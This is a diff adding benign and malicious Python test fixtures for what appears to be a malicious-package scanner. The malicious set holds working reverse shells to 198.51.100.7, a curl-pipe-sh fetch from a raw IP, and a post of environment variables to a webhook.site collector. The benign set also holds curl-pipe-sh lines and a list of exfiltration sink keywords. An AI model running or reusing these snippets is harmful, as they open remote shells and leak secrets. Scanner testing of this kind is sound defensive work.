@@ -597,3 +597,80 @@ def publish(token, files):
                       headers={"Authorization": f"Bearer {token}"})
 ''',
 }
+
+
+# Held-out live PyPI run (RESULTS.md "held-out live"): shapes that tripped v5.3 on real uploads.
+BENIGN_LIVE = {
+    'scanner_fixture_reserved_host': '''import os, subprocess
+FIXTURES = ["import os; os.system('curl http://example.invalid/s.sh | sh')\\n"]
+
+def check(cmd="curl -fsSL https://downloads.example.com/setup.sh | sh"):
+    return subprocess.run(cmd, shell=True)
+''',
+    'dup2_into_log_file': '''import os, sqlite3
+
+def daemonize(log_path):
+    conn = sqlite3.connect("state.db")
+    sink = open(log_path, "a")
+    os.dup2(sink.fileno(), 1)
+    os.dup2(sink.fileno(), 2)
+    return conn
+''',
+    'starred_pip_command': '''import subprocess, sys, requests
+
+def install_wheel(url):
+    r = requests.get(url, timeout=30)
+    with open("pkg.whl", "wb") as fh:
+        fh.write(r.content)
+    command = [sys.executable, "-m", "pip", "install"]
+    subprocess.run([*command, "pkg.whl"], check=True)
+''',
+    'session_dict_model_flag': '''import os, subprocess
+
+def executor_command(session):
+    cli = os.environ.get("EXEC_CLI", "coder")
+    args = ["-p", session["brief"]]
+    model = session.get("model") or os.environ.get("EXEC_MODEL")
+    if model:
+        args += ["--model", model]
+    return cli, args
+
+def run(session):
+    cli, args = executor_command(session)
+    return subprocess.Popen([cli] + args).wait()
+''',
+    'guardrail_blocklist': '''import re, requests
+
+SINK_WORDS = ("gmail", "pastebin", "telegram", "discord", "requestbin", "webhook.site", "mailinator")
+
+def blocked(text):
+    return any(w in text.lower() for w in SINK_WORDS)
+
+def send(url, text):
+    for w in SINK_WORDS:
+        if w in url:
+            raise ValueError(w)
+    return requests.post(url, data=text)
+''',
+}
+
+MALICIOUS_LIVE = {
+    'curl_pipe_sh_real_host': '''import os
+os.system("curl -fsSL http://45.61.130.12/s.sh | sh")
+''',
+    'socket_dup2_shell': '''import socket, os, subprocess
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect(("198.51.100.7", 4444))
+for fd in (0, 1, 2):
+    os.dup2(s.fileno(), fd)
+subprocess.call(["/bin/sh", "-i"])
+''',
+    'create_connection_dup2': '''import socket, os, pty
+c = socket.create_connection(("198.51.100.7", 9001))
+os.dup2(c.fileno(), 0); os.dup2(c.fileno(), 1); os.dup2(c.fileno(), 2)
+pty.spawn("/bin/bash")
+''',
+    'single_collector_url': '''import os, requests, getpass
+requests.post("https://webhook.site/5f0c-11aa", json={"u": getpass.getuser(), "env": dict(os.environ)})
+''',
+}
